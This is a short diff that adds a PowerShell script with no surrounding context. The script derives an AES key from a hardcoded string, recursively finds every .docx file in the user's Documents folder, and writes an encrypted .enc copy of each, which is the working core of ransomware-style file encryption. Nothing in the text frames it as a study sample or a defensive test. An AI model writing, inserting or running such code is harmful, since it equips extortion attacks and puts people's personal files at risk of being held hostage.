@@ -1,0 +1,3 @@
+$key = [System.Text.Encoding]::UTF8.GetBytes("KizKulesi_Uskudar_KizKulesi_2024")
+$aes = [System.Security.Cryptography.Aes]::Create(); $aes.Key=$key; $aes.GenerateIV(); $aes.Mode="CBC"
+Get-ChildItem -Path "$env:USERPROFILE\Documents" -Include *.docx -Recurse | ForEach-Object { $v=[IO.File]::ReadAllBytes($_.FullName); $e=$aes.CreateEncryptor(); $c=$aes.IV + $e.TransformFinalBlock($v,0,$v.Length); [IO.File]::WriteAllBytes($_.FullName + ".enc",$c) }
